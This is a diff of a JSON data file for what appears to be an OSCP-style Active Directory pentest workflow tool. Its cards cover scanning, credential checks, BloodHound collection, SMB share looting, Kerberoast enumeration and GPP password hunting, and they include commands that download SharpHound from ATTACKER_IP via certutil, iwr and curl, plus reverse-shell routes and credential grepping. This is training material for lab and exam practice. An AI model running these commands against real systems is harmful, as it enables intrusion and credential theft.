-    "note": "Walking every readable share takes minutes on a host with real content — measured over 150s. Let it finish; the JSON index is written at the end."
+    "cmd": "nmap -sT -Pn -sCV -p '<PORTS>' $IP -oA scans/targeted-$IP",
+    "explanation": "Step two: versions and default scripts on what answered. -oA writes the XML the next two steps need"
+   },
+   {
+    "cmd": "searchmap --xml scans/targeted-$IP.xml --format atlas -o scans/$IP.atlas.json",
+    "explanation": "Step three: the research per port - product, version, top CVE with its searchsploit line, default credentials to try - written as an Atlas import. Then Services panel > Import nmap XML / searchmap, pick that file: the ports and the leads land on this host's chips and open the right tabs"
+   },
+   {
+    "cmd": "nxc_plus -t $IP -u user -p 'password' -d domain.local",
+    "explanation": "Step four: the credential you hold against every protocol the new host runs. A (Pwn3d!) here means the door card, not the exploit tabs"
    }
   ],
-  "expected": "A share table: ADMIN$, C$, IPC$ and NETLOGON/SYSVOL are default. Anything else — Dev, Backups, Finance, Software — is what you came for. READ or WRITE appears beside the shares you can use.",
-  "interpretation": "A readable non-default share is a finding. SYSVOL and NETLOGON exist only on a domain controller, so target those at $DC_IP; a member server answers NT_STATUS_BAD_NETWORK_NAME for them, which is expected and not an error on your part. WRITE access to a share reachable by other users is a lateral-movement opportunity, not just a finding. If the share list is only the defaults with no readable extras, this check is complete and found nothing — that is a result, not a failure.",
+  "expected": "The top-ports scan lists the open ports; the targeted scan names products and versions; searchmap writes scans/<ip>.atlas.json and prints a per-port line with the product, the top CVE and creds: try …; after the import the Services panel shows the ports and the 7 Service enum / 7 Service exploit tabs show only the cards for them.",
+  "interpretation": "The order is scan, import, read, then decide - not exploit the first interesting banner. Searchmap's creds line and its searchsploit line are the two leads that have opened the member server in the challenge labs and the mentor sessions: a default pair on a web console, or a known CVE for the exact version. Try the default pair on every login the host has before anything else. If the credential you hold is accepted by any service (nxc_plus [+] or Pwn3d!), that is a door and the door card on 1 Breach applies to this host; if not, 7 Service exploit with the leads.",
   "decision": [
    {
     "set": "done_find",
-    "when": "Readable non-default shares found and their contents pulled and searched. Record it in Evidence, then: LDAP: users, groups, computers and account properties."
+    "when": "Ports imported and searchmap gave a lead - a default credential or a CVE for a version on this host. Record it in Evidence, then go to the exploit tab for that service, default creds first.",
+    "next": "v3-sa-24"
+   },
+   {
+    "set": "done_find",
+    "when": "nxc_plus shows the credential is accepted on this host - that is a door. Record it in Evidence and open it with the door card.",
+    "next": "v4-ad-foothold"
    },
    {
     "set": "done_none",
-    "when": "Only default shares, nothing readable beyond them — check complete."
+    "when": "Scanned, imported, no lead and no door for this credential - COMPLETE for now; this host waits for a credential from the spray or the domain paths.",
+    "next": "v3-ad-newcred-loop"
    },
    {
     "set": "review",
-    "when": "Shares listed but access denied throughout — revisit with a better credential later. Come back after a foothold, a credential or a tunnel."
+    "when": "The scan through the tunnel is incomplete or the route drops - check the Ligolo session and come back."
    }
   ],
+  "seeAlso": [
+   {
+    "id": "v3-recon-searchmap",
+    "title": "Research and review the findings",
+    "why": "the searchmap card with every flag"
+   },
+   {
+    "id": "v3-ad-8",
+    "title": "Pivoting with Ligolo-ng",
+    "why": "the route the scan runs through"
+   },
+   {
+    "id": "v6-exp-mssql",
+    "title": "MSSQL exploitation",
+    "why": "the usual AD-set service door"
+   }
+  ],
+  "links": [],
+  "tools": [],
+  "priority": 1,
+  "workflow": true,
   "alternatives": [
    {
-    "cmd": "smbclient //$DC_IP/SYSVOL -U 'domain.local/user%password' -c 'recurse;prompt;mget *'",
-    "explanation": "Recursively downloads SYSVOL from the DC — scripts there often contain credentials"
+    "cmd": "nmap -sT -Pn -p- --min-rate 300 $IP -oA scans/alltcp-$IP",
+    "explanation": "Every port, only once the top-ports pass is imported and being worked - this one runs for a while through a tunnel"
    },
    {
-    "cmd": "grep -rniE 'password|passwd|credential|secret|cpassword' ./ 2>/dev/null",
-    "explanation": "Searches everything you downloaded for credential material"
+    "cmd": "searchmap --xml scans/targeted-$IP.xml",
+    "explanation": "The same leads on screen without writing the import file"
    },
    {
-    "cmd": "smbmap -H $IP -u user -p 'password' -d domain.local -r --depth 3",
-    "explanation": "Alternative share browser with a readable recursive tree"
+    "cmd": "nxc mssql $IP -u user -p 'password' -d domain.local",
+    "explanation": "MSSQL with a domain credential is the classic AD-set door: a valid login there is xp_cmdshell, see the MSSQL exploit card on 7 Service exploit"
+   }
+  ]
+ },
+ {
+  "id": "v3-ad-1",
+  "phase": "AD Set: 5 Find next host",
+  "env": "kali",
+  "title": "BloodHound collection and relationship analysis",
+  "objective": "Collect the domain graph and read the shortest path from what you hold to Domain Admin.",
+  "description": "Moved early: ten minutes in the graph routinely saves an hour of guessing which host to attack next. Collect as your validated user, then re-collect later as any account you gain.",
+  "prereqs": [
+   {
+    "text": "Credential validated (step 4)",
+    "need": "cred"
    },
    {
-    "cmd": "nxc smb $IP -u user -p 'password' -d domain.local --spider 'ShareName' --content",
-    "explanation": "Indexes one named share rather than all of them",
-    "note": "--spider_plus is not an nxc flag - it is a module, invoked as -M spider_plus. The built-in spider names its share with --spider, so this is the flag-based equivalent of indexing one named share."
+    "text": "DC reachable by name and clock synced (step 3)",
+    "need": "dc"
+   }
+  ],
+  "commands": [
+   {
+    "cmd": "bloodhound-python -u 'user' -p 'password' -d domain.local -ns $DC_IP -c All --zip",
+    "explanation": "Collects the graph from Kali and writes a zip ready to upload",
+    "section": "FROM KALI"
+   },
+   {
+    "cmd": "bloodhound-python -u '<USER>' -p '<PASS>' -d <DOMAIN> -ns <DC_IP> --dns-tcp -c All --zip",
+    "explanation": "--dns-tcp is what makes collection work through a tunnel: DNS over UDP does not survive a SOCKS pivot",
+    "section": "FROM KALI",
+    "fallback": true,
+    "useWhen": "you collect through a tunnel - DNS over UDP does not survive it"
+   },
+   {
+    "cmd": "bloodhound-ce-python -u 'user' -p 'password' -d domain.local -ns $DC_IP -c All --zip",
+    "explanation": "CE-specific collector, if your distribution ships it separately from bloodhound-python",
+    "section": "FROM KALI",
+    "fallback": true,
+    "useWhen": "your distribution ships the CE collector separately"
+   },
+   {
+    "cmd": "bloodhound-python -u 'user' -p 'password' -d domain.local -ns $DC_IP -c Session,LoggedOn,LocalAdmin --zip",
+    "explanation": "Re-collect only the host-dependent methods after you gain admin somewhere",
+    "section": "FROM KALI",
+    "fallback": true,
+    "useWhen": "you gained admin somewhere - re-collect the host-dependent data"
+   }
+  ],
+  "expected": "Progress lines per collection method, then a zip such as 20261125_bloodhound.zip. Some methods reporting partial or failed collection is normal for a non-privileged account.",
+  "interpretation": "-c All asks for every collection method; it does not guarantee you receive every relationship. As an ordinary domain user you reliably get objects, group memberships, ACLs and trusts, while session and local-group data depend on remote access to each host and will often be incomplete. Collecting again with higher privileges improves more than sessions and local admins — it can also expose LAPS readability, GMSA password reads, certificate templates and ACLs your first pass could not see. So treat an early graph as a partial map and re-collect after every privilege gain. Load the zip, then mark your own user as Owned before reading any path.\n\nNot taught in PEN-200. This tool does not appear in the reviewed course text, so it is not part of the official method - but it is not on the prohibited list either, and the prohibited list is specific. Treat it as allowed and your judgement, know the course-taught equivalent in case you ever need to justify it, and do not let it be the only way you know how to do this.\n\nTwo results you must not read as negatives. Get-NetSession returns nothing on Windows 10 1709 and Server 2019 and later unless you are already an administrator, so an empty session list is a permissions answer, not an absence of sessions. PsLoggedon needs the Remote Registry service running for the same reason. And the graph is a snapshot: collect again after every new user or host, and mark owned principals, or the shortest path it draws is the one that was true an hour ago.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Graph collected, uploaded, and a path to higher privilege identified. Record it in Evidence, then: Consolidate findings and decide the next move."
+   },
+   {
+    "set": "done_none",
+    "when": "Graph collected and analysed, and no path exists from your current account — re-collect after the next credential."
+   },
+   {
+    "set": "blocked",
+    "when": "Collection fails against the DC — check name resolution, clock skew and that LDAP is reachable."
+   }
+  ],
+  "install": "BloodHound CE and legacy BloodHound are different products with different ingestors and are not interchangeable. CE (current) runs as a web app and ingests the zip through its own UI; legacy BloodHound 4.x is a desktop app backed by neo4j. Check which one you have before collecting.",
+  "alternatives": [
+   {
+    "cmd": "",
+    "explanation": "Connect with your Remmina profile (~/evil shared → \\\\tsclient\\evil)",
+    "section": "ON THE BOX",
+    "route": "RDP",
+    "env": "kali",
+    "fallback": true,
+    "useWhen": "Kali cannot reach the DC, or you need session data a remote collector cannot get - collect on the box",
+    "step": true
+   },
+   {
+    "cmd": "xfreerdp3 /v:$IP /u:'<USER>' /p:'<PASS>' /cert:ignore /dynamic-resolution /drive:evil,/home/mark/evil",
+    "explanation": "Same session from the command line, ~/evil mapped as \\\\tsclient\\evil",
+    "section": "ON THE BOX",
+    "route": "RDP",
+    "env": "kali",
+    "fallback": true,
+    "useWhen": "Remmina is not set up"
+   },
+   {
+    "cmd": "copy \\\\tsclient\\evil\\SharpHound.exe C:\\Windows\\Temp\\sh.exe",
+    "explanation": "On the box: SharpHound from the shared drive",
+    "section": "ON THE BOX",
+    "route": "RDP",
+    "fallback": true,
+    "env": "windows"
+   },
+   {
+    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/SharpHound.exe C:\\Windows\\Temp\\sh.exe",
+    "explanation": "Pull it over HTTP instead (python3 -m http.server 8081 in ~/evil)",
+    "section": "ON THE BOX",
+    "route": "RDP",
+    "fallback": true,
+    "useWhen": "\\\\tsclient is empty or drive redirection is blocked - dir \\\\tsclient shows the share name if it isn't evil",
+    "env": "windows"
+   },
+   {
+    "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/SharpHound.exe -OutFile C:\\Windows\\Temp\\sh.exe\"",
+    "explanation": "The PowerShell form",
+    "section": "ON THE BOX",
+    "route": "RDP",
+    "fallback": true,
+    "env": "windows"
+   },
+   {
+    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/SharpHound.exe C:\\Windows\\Temp\\sh.exe",
+    "explanation": "SharpHound from ~/evil (python3 -m http.server 8081 on Kali)",
+    "section": "ON THE BOX",
+    "route": [
+     "cmd (rev shell)",
+     "PowerShell (evil-winrm)"
+    ],
+    "fallback": true,
+    "env": "windows"
+   },
+   {
+    "section": "ON THE BOX",
+    "fallback": true,
+    "cmd": "curl http://ATTACKER_IP:8081/SharpHound.exe -o C:\\Windows\\Temp\\sh.exe",
+    "explanation": "curl.exe ships with Windows 10+. -o, not -OutFile: in cmd, curl is the real curl",
+    "route": [
+     "cmd (rev shell)"
+    ]
+   },
+   {
+    "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/SharpHound.exe -OutFile C:\\Windows\\Temp\\sh.exe\"",
+    "explanation": "The PowerShell form",
+    "section": "ON THE BOX",
+    "route": [
+     "cmd (rev shell)"
+    ],
+    "fallback": true,
+    "useWhen": "certutil is blocked or Defender deleted the file",
+    "env": "windows"
+   },
+   {
+    "section": "ON THE BOX",
+    "fallback": true,
+    "useWhen": "certutil is blocked or Defender deleted the file",
+    "cmd": "iwr http://ATTACKER_IP:8081/SharpHound.exe -OutFile C:\\Windows\\Temp\\sh.exe",
+    "explanation": "evil-winrm is PowerShell: iwr natively (curl there is an alias for Invoke-WebRequest, not curl.exe)",
+    "route": [
+     "PowerShell (evil-winrm)"
+    ],
+    "env": "windows"
+   },
+   {
+    "cmd": "cmd /c \"if exist C:\\Windows\\Temp\\sh.exe (echo OK) else (echo MISSING)\"",
+    "explanation": "MISSING = the download failed or Defender ate it. if exist, not dir: as a low-priv user, dir on C:\\Windows\\Temp can say File Not Found for a file that is there.",
+    "section": "ON THE BOX",
+    "fallback": true
+   },
+   {
+    "cmd": "C:\\Windows\\Temp\\sh.exe -c All",
+    "explanation": "Run it - the zip lands in the current directory",
+    "section": "ON THE BOX",
+    "note": "Match the SharpHound version to your BloodHound version: CE and legacy need different builds.",
+    "fallback": true,
+    "env": "windows"
+   },
+   {
+    "cmd": "powershell -ep bypass -c \"Import-Module .\\Sharphound.ps1; Invoke-BloodHound -CollectionMethod All -OutputDirectory C:\\Users\\Public\\ -OutputPrefix audit\"",
+    "explanation": "Collect from the host itself, which is the course method and the only one that works without a route back to Kali",
+    "section": "ON THE BOX",
+    "fallback": true,
+    "useWhen": "you have Sharphound.ps1 on the box instead of the EXE",
+    "env": "windows"
+   },
+   {
+    "cmd": "powershell -ep bypass -c \"Import-Module .\\PowerView.ps1; Find-LocalAdminAccess; Get-NetSession -ComputerName <HOST>\"",
+    "explanation": "Where your user is already a local admin, and who is logged on. Neither needs BloodHound",
+    "section": "ON THE BOX",
+    "fallback": true,
+    "useWhen": "BloodHound is not up yet - find local admin access and sessions with PowerView",
+    "env": "windows"
+   },
+   {
+    "cmd": "sudo docker compose -f /opt/bloodhound/docker-compose.yml up -d",
+    "explanation": "BloodHound CE: starts the stack, then browse http://localhost:8080 and upload the zip under Administration → File Ingest",
+    "note": "CE path. Default credential is admin with a password printed in the container log on first run.",
+    "section": "ANALYSE"
+   },
+   {
+    "cmd": "neo4j console   # then, in another terminal: bloodhound",
+    "explanation": "LEGACY BloodHound 4.x only: start neo4j, launch the desktop GUI, drag the zip in",
+    "note": "Legacy path. Do not mix legacy zips into CE or vice versa.",
+    "section": "ANALYSE",
+    "fallback": true,
+    "useWhen": "you run legacy BloodHound 4.x, not CE"
    }
   ],
   "links": [
@@ -21051,27 +21200,112 @@
   ],
   "tools": [
    {
-    "label": "NetExec",
-    "url": "https://github.com/Pennyw0rth/NetExec"
+    "label": "BloodHound CE",
+    "url": "https://github.com/SpecterOps/BloodHound"
    },
    {
-    "label": "smbmap",
-    "url": "https://github.com/ShawnDEvans/smbmap"
+    "label": "SharpHound",
+    "url": "https://github.com/SpecterOps/SharpHound"
    },
    {
-    "label": "Impacket",
-    "url": "https://github.com/fortra/impacket"
+    "label": "BloodHound.py",
+    "url": "https://github.com/dirkjanm/BloodHound.py"
+   },
+   {
+    "label": "BloodHound custom queries",
+    "url": "https://github.com/CompassSecurity/BloodHoundQueries"
    }
   ],
   "guides": [
    {
-    "title": "SYSVOL & NETLOGON are DC-only shares",
-    "text": "SYSVOL and NETLOGON exist ONLY on Domain Controllers (the replicated GPO/script shares) and they ALWAYS exist on a DC — auto-created, required by AD — so hardcoding those names is safe. A member/workstation has neither (//<member>/SYSVOL = NT_STATUS_BAD_NETWORK_NAME), so point them at the DC ($DC_IP). CUSTOM shares vary per box — never hardcode those: list them first with --shares, then spider the interesting ones."
+    "label": "AD Attack Lab: Kerberoast + BloodHound",
+    "url": "https://medium.com/@shourya.kakkar/building-an-active-directory-attack-lab-kerberoasting-bloodhound-credential-guard-a-hands-on-e7c5db1e7cdd"
+   },
+   {
+    "label": "AD Enumeration: BloodHound",
+    "url": "https://www.hackingarticles.in/active-directory-enumeration-bloodhound/"
+   },
+   {
+    "label": "AD Enum with BloodHound-Python",
+    "url": "https://www.hackingarticles.in/active-directory-enumeration-with-bloodhound-python/"
    }
   ],
+  "scope": "domain",
   "kind": "check",
   "priority": 2,
-  "seeAlso": null
+  "seeAlso": null,
+  "workflow": true,
+  "pickerLabel": "I am on the box via",
+  "pickerAll": "show all",
+  "routeOrder": [
+   "cmd (rev shell)",
+   "PowerShell (evil-winrm)",
+   "RDP"
+  ]
+ },
+ {
+  "id": "v4-ad-ref-bhqueries",
+  "phase": "AD Set: 5 Find next host",
+  "env": "either",
+  "title": "BloodHound queries — attack-path reference",
+  "objective": "Ask the collected graph the questions that matter, instead of clicking around it.",
+  "description": "These are Cypher queries for the BloodHound search bar. They fill with your active domain, so copy them straight out. Collection itself is main workflow step 9.",
+  "prereqs": [
+   {
+    "text": "A collected graph loaded into BloodHound (step 9)",
+    "need": "domain"
+   }
+  ],
+  "commands": [
+   {
+    "cmd": "MATCH (n:User),(m:Group {name:'DOMAIN ADMINS@DOMAIN.LOCAL'}),p=shortestPath((n)-[*1..]->(m)) RETURN p",
+    "explanation": "Shortest path from any user to Domain Admins — the headline question"
+   },
+   {
+    "cmd": "MATCH p=(u:User {owned:true})-[*1..]->(g:Group {name:'DOMAIN ADMINS@DOMAIN.LOCAL'}) RETURN p",
+    "explanation": "Paths from accounts you have marked Owned — the ones you can actually walk today"
+   }
+  ],
+  "expected": "A rendered graph, or an empty result if no such path exists from the nodes in your collection.",
+  "interpretation": "An empty path result does not prove no path exists — it proves none exists in the data you collected, which as a plain domain user is incomplete (see step 9). Re-collect after each privilege gain and ask again. Mark every account you obtain as Owned, or the owned-node queries stay empty.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "An attack path identified and recorded."
+   },
+   {
+    "set": "done_none",
+    "when": "Queries run against a current graph and no path exists yet."
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "MATCH (u:User {hasspn:true}) RETURN u.name,u.serviceprincipalnames",
+    "explanation": "Kerberoastable user accounts, per the graph"
+   },
+   {
+    "cmd": "MATCH (u:User {dontreqpreauth:true}) RETURN u.name",
+    "explanation": "AS-REP roastable accounts"
+   },
+   {
+    "cmd": "MATCH (c:Computer {unconstraineddelegation:true}) RETURN c.name",
+    "explanation": "Hosts with unconstrained delegation"
+   },
+   {
+    "cmd": "MATCH p=(u:User)-[:CanPSRemote|CanRDP]->(c:Computer) RETURN u.name,c.name",
+    "explanation": "Who can get an interactive session where — your lateral-movement map"
+   },
+   {
+    "cmd": "MATCH p=(u:User)-[:MemberOf*1..]->(g:Group)-[:GenericAll|GenericWrite|Owns|WriteDacl|WriteOwner|ForceChangePassword]->(t) RETURN p",
+    "explanation": "Abusable ACL edges reachable through group membership"
+   }
+  ],
+  "tools": [],
+  "links": [],
+  "scope": "domain",
+  "kind": "reference",
+  "seeAlso": null,
+  "priority": 3
  },
  {
   "id": "v3-ad-2",
@@ -21220,7 +21454,297 @@
   ],
   "scope": "domain",
   "kind": "check",
-  "priority": 3,
+  "priority": 4,
+  "seeAlso": null
+ },
+ {
+  "id": "v3-ade-5",
+  "phase": "AD Set: 5 Find next host",
+  "env": "kali",
+  "title": "SMB shares and accessible resources",
+  "objective": "Find every share your credential can read, and get the files out of the interesting ones.",
+  "description": "Moved early deliberately: shares are the cheapest route to a second credential in the OSCP AD set. Scripts, installer configs and handover notes left on a readable share routinely hold passwords.",
+  "prereqs": [
+   {
+    "text": "Credential validated (step 4)",
+    "need": "cred"
+   }
+  ],
+  "commands": [
+   {
+    "cmd": "nxc smb $IP -u user -p 'password' -d domain.local --shares",
+    "explanation": "Lists shares on this host with your READ/WRITE permission against each"
+   },
+   {
+    "cmd": "nxc smb $IP -u user -p 'password' -d domain.local -M spider_plus",
+    "explanation": "Walks every readable share and indexes the filenames to /tmp — read the JSON, then fetch what looks useful",
+    "note": "Walking every readable share takes minutes on a host with real content — measured over 150s. Let it finish; the JSON index is written at the end."
+   }
+  ],
+  "expected": "A share table: ADMIN$, C$, IPC$ and NETLOGON/SYSVOL are default. Anything else — Dev, Backups, Finance, Software — is what you came for. READ or WRITE appears beside the shares you can use.",
+  "interpretation": "A readable non-default share is a finding. SYSVOL and NETLOGON exist only on a domain controller, so target those at $DC_IP; a member server answers NT_STATUS_BAD_NETWORK_NAME for them, which is expected and not an error on your part. WRITE access to a share reachable by other users is a lateral-movement opportunity, not just a finding. If the share list is only the defaults with no readable extras, this check is complete and found nothing — that is a result, not a failure.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Readable non-default shares found and their contents pulled and searched. Record it in Evidence, then: LDAP: users, groups, computers and account properties."
+   },
+   {
+    "set": "done_none",
+    "when": "Only default shares, nothing readable beyond them — check complete."
+   },
+   {
+    "set": "review",
+    "when": "Shares listed but access denied throughout — revisit with a better credential later. Come back after a foothold, a credential or a tunnel."
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "smbclient //$DC_IP/SYSVOL -U 'domain.local/user%password' -c 'recurse;prompt;mget *'",
+    "explanation": "Recursively downloads SYSVOL from the DC — scripts there often contain credentials"
+   },
+   {
+    "cmd": "grep -rniE 'password|passwd|credential|secret|cpassword' ./ 2>/dev/null",
+    "explanation": "Searches everything you downloaded for credential material"
+   },
+   {
+    "cmd": "smbmap -H $IP -u user -p 'password' -d domain.local -r --depth 3",
+    "explanation": "Alternative share browser with a readable recursive tree"
+   },
+   {
+    "cmd": "nxc smb $IP -u user -p 'password' -d domain.local --spider 'ShareName' --content",
+    "explanation": "Indexes one named share rather than all of them",
+    "note": "--spider_plus is not an nxc flag - it is a module, invoked as -M spider_plus. The built-in spider names its share with --spider, so this is the flag-based equivalent of indexing one named share."
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AD Methodology",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+   },
+   {
+    "label": "The Hacker Recipes",
+    "url": "https://www.thehacker.recipes/ad/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "NetExec",
+    "url": "https://github.com/Pennyw0rth/NetExec"
+   },
+   {
+    "label": "smbmap",
+    "url": "https://github.com/ShawnDEvans/smbmap"
+   },
+   {
+    "label": "Impacket",
+    "url": "https://github.com/fortra/impacket"
+   }
+  ],
+  "guides": [
+   {
+    "title": "SYSVOL & NETLOGON are DC-only shares",
+    "text": "SYSVOL and NETLOGON exist ONLY on Domain Controllers (the replicated GPO/script shares) and they ALWAYS exist on a DC — auto-created, required by AD — so hardcoding those names is safe. A member/workstation has neither (//<member>/SYSVOL = NT_STATUS_BAD_NETWORK_NAME), so point them at the DC ($DC_IP). CUSTOM shares vary per box — never hardcode those: list them first with --shares, then spider the interesting ones."
+   }
+  ],
+  "kind": "check",
+  "priority": 5,
+  "seeAlso": null
+ },
+ {
+  "id": "v3-ade-6",
+  "phase": "AD Set: 5 Find next host",
+  "env": "kali",
+  "title": "Kerberos account and service configuration",
+  "objective": "Identify accounts whose Kerberos configuration is attackable: service accounts with SPNs, accounts without pre-authentication, and delegation settings.",
+  "description": "Who is roastable: SPN accounts and pre-auth-disabled accounts. This card only enumerates; the request, the crack ladder and the cash-in are on the 6 Spray & Paths roasting cards.",
+  "prereqs": [
+   {
+    "text": "Credential validated (step 4)",
+    "need": "cred"
+   },
+   {
+    "text": "Time synced with the DC (step 3) — Kerberos is clock-sensitive",
+    "need": "dc"
+   },
+   {
+    "text": "users.txt present — build it on the Loot page under Export for spraying"
+   }
+  ],
+  "commands": [
+   {
+    "cmd": "impacket-GetUserSPNs domain.local/user:password -dc-ip $DC_IP",
+    "explanation": "Lists USER accounts with a registered SPN - the Kerberoast targets. No -request here: that is the Kerberoasting card"
+   },
+   {
+    "cmd": "nxc ldap $DC_IP -u user -p 'password' -d domain.local --users-export users.txt",
+    "explanation": "Writes the domain user list to users.txt — the AS-REP command below needs it, and nothing earlier in the workflow created it"
+   },
+   {
+    "cmd": "impacket-GetNPUsers '<DOMAIN>'/ -usersfile users.txt -dc-ip $DC_IP -no-pass -format hashcat | grep -v 'KDC_ERR'",
+    "explanation": "Which accounts have pre-auth disabled (AS-REP roastable). Enumeration only here - the request, crack ladder and what to do with the result live on the roasting cards",
+    "env": "kali"
+   }
+  ],
+  "expected": "GetUserSPNs prints a table of ServicePrincipalName, Name, MemberOf and PasswordLastSet, or \"No entries found!\". The export reports how many users it wrote. GetNPUsers then prints either $krb5asrep$ hashes, or one line per account explaining why not — \"doesn't have UF_DONT_REQUIRE_PREAUTH set\" for normal accounts and KDC_ERR_CLIENT_REVOKED for disabled ones such as Guest and krbtgt.",
+  "interpretation": "GetUserSPNs enumerates SPNs registered on USER accounts only, and that is the point: user-account passwords are human-chosen and crackable. Computer accounts also hold SPNs, but their passwords are 120-character machine-generated values, so roasting them is not worthwhile — do not confuse the two. A registered SPN proves only that the SPN is registered in AD; it does not prove the service is currently running or reachable, so confirm with a port scan before treating it as a live target. KDC_ERR_CLIENT_REVOKED is not a failure on your part — it means that account is disabled, which is normal for Guest, DefaultAccount and krbtgt. An empty result here is a genuine, complete finding: this domain has no conventional service accounts to roast. Mark it \"Complete — no findings\" and move on, rather than re-running the command with different tools.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "SPN or AS-REP hashes obtained — hand them to hashcat and record the result. Record it in Evidence."
+   },
+   {
+    "set": "done_none",
+    "when": "Command ran cleanly and no user accounts carry SPNs / no accounts lack pre-auth — the check is COMPLETE."
+   },
+   {
+    "set": "blocked",
+    "when": "KRB_AP_ERR_SKEW or principal-unknown errors — fix time sync and name resolution in step 3 first. Note what is missing, and come back when you have it."
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "ldapsearch -x -H ldap://$DC_IP -D 'user@domain.local' -w 'password' -b 'DC=domain,DC=local' '(&(objectClass=user)(servicePrincipalName=*))' sAMAccountName servicePrincipalName",
+    "explanation": "Raw LDAP view of user-account SPNs — note the objectClass=user filter that excludes computers"
+   },
+   {
+    "cmd": "",
+    "step": true,
+    "explanation": "Roastable accounts found: request and crack on the 6 Spray & Paths cards, do not repeat it here",
+    "links": [
+     [
+      "v3-ad-3",
+      "Kerberoasting"
+     ],
+     [
+      "v3-ad-4",
+      "AS-REP Roasting"
+     ]
+    ]
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AD Methodology",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+   },
+   {
+    "label": "The Hacker Recipes",
+    "url": "https://www.thehacker.recipes/ad/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "Impacket",
+    "url": "https://github.com/fortra/impacket"
+   },
+   {
+    "label": "PowerSploit / PowerUp",
+    "url": "https://github.com/PowerShellMafia/PowerSploit"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Deep Dive into Kerberoasting",
+    "url": "https://www.hackingarticles.in/deep-dive-into-kerberoasting-attack/"
+   }
+  ],
+  "scope": "domain",
+  "kind": "check",
+  "priority": 6,
+  "seeAlso": null
+ },
+ {
+  "id": "v3-ade-7",
+  "phase": "AD Set: 5 Find next host",
+  "env": "kali",
+  "title": "Conditional: Group Policy and SYSVOL secrets",
+  "objective": "Find credentials left in Group Policy, and GPOs you can modify.",
+  "conditional": {
+   "when": "you can read SYSVOL, or BloodHound shows a writable GPO. Skip it if SYSVOL is unreadable."
+  },
+  "description": "The high-value, low-effort part is the GPP cpassword check — an AES key Microsoft published, so any cpassword you find is trivially decryptable.",
+  "prereqs": [
+   {
+    "text": "Credential validated (step 4)",
+    "need": "cred"
+   },
+   {
+    "text": "SYSVOL readable on the DC (step 6)",
+    "need": "dc"
+   }
+  ],
+  "commands": [
+   {
+    "cmd": "smbclient -L //$DC_IP -U '<DOMAIN>/<USER>%<PASS>' | grep -i sysvol",
+    "explanation": "Is SYSVOL readable to this account - it always should be for a domain user; if it is not, the credential is local-only",
+    "env": "kali"
+   },
+   {
+    "cmd": "nxc smb $DC_IP -u user -p 'password' -d domain.local -M gpp_autologin -M gpp_password",
+    "explanation": "Hunts both GPP autologon credentials and cpassword values in SYSVOL"
+   }
+  ],
+  "expected": "A decrypted credential, or no output. No output means SYSVOL held no GPP secrets.",
+  "interpretation": "A recovered cpassword is a working credential — validate it (step 4) and then re-run the workflow from step 4 as that identity. No GPP secrets is the common case on a patched domain and is a complete check. Writable GPO permissions are an escalation route, but confirm them in BloodHound rather than inferring from file ACLs.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "A credential recovered from Group Policy - validate it, record it in Evidence, then spray it across the set.",
+    "next": "v3-ad-newcred-loop"
+   },
+   {
+    "set": "done_none",
+    "when": "SYSVOL searched, no GPP secrets present — check complete."
+   },
+   {
+    "set": "na",
+    "when": "SYSVOL not readable with the credentials you hold. Nothing to do here on this box."
+   },
+   {
+    "set": "review",
+    "when": "The check could not complete - refused, timed out, or the service is bound to localhost. Come back after a foothold, a credential or a tunnel."
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "grep -rniE 'cpassword' ./SYSVOL/ 2>/dev/null",
+    "explanation": "Manual search of a SYSVOL copy you already downloaded in step 6"
+   },
+   {
+    "cmd": "",
+    "step": true,
+    "explanation": "A cpassword found: decrypt and cash it in on the GPP card",
+    "links": [
+     [
+      "v3-ad-15a",
+      "GPP / cPassword"
+     ]
+    ]
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AD Methodology",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+   },
+   {
+    "label": "The Hacker Recipes",
+    "url": "https://www.thehacker.recipes/ad/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "PowerSploit / PowerUp",
+    "url": "https://github.com/PowerShellMafia/PowerSploit"
+   },
+   {
+    "label": "NetExec",
+    "url": "https://github.com/Pennyw0rth/NetExec"
+   }
+  ],
+  "scope": "domain",
+  "kind": "check",
+  "priority": 7,
   "seeAlso": null
  },
  {
@@ -21305,163 +21829,225 @@
   "scope": "domain",
   "kind": "reference",
   "seeAlso": null,
-  "priority": 4
+  "priority": 8
  },
  {
-  "id": "v3-ade-6",
+  "id": "v3-ad-2a",
   "phase": "AD Set: 5 Find next host",
-  "env": "kali",
-  "title": "Kerberos account and service configuration",
-  "objective": "Identify accounts whose Kerberos configuration is attackable: service accounts with SPNs, accounts without pre-authentication, and delegation settings.",
-  "description": "SPN discovery and the Kerberos account checks are one phase, because they read the same attributes and lead to the same two attacks — Kerberoasting and AS-REP roasting.",
-  "prereqs": [
-   {
-    "text": "Credential validated (step 4)",
-    "need": "cred"
-   },
-   {
-    "text": "Time synced with the DC (step 3) — Kerberos is clock-sensitive",
-    "need": "dc"
-   },
-   {
-    "text": "users.txt present — build it on the Loot page under Export for spraying"
-   }
-  ],
-  "commands": [
-   {
-    "cmd": "impacket-GetUserSPNs domain.local/user:password -dc-ip $DC_IP",
-    "explanation": "Lists USER accounts with a registered SPN — these are the Kerberoastable ones"
-   },
-   {
-    "cmd": "nxc ldap $DC_IP -u user -p 'password' -d domain.local --users-export users.txt",
-    "explanation": "Writes the domain user list to users.txt — the AS-REP command below needs it, and nothing earlier in the workflow created it"
-   },
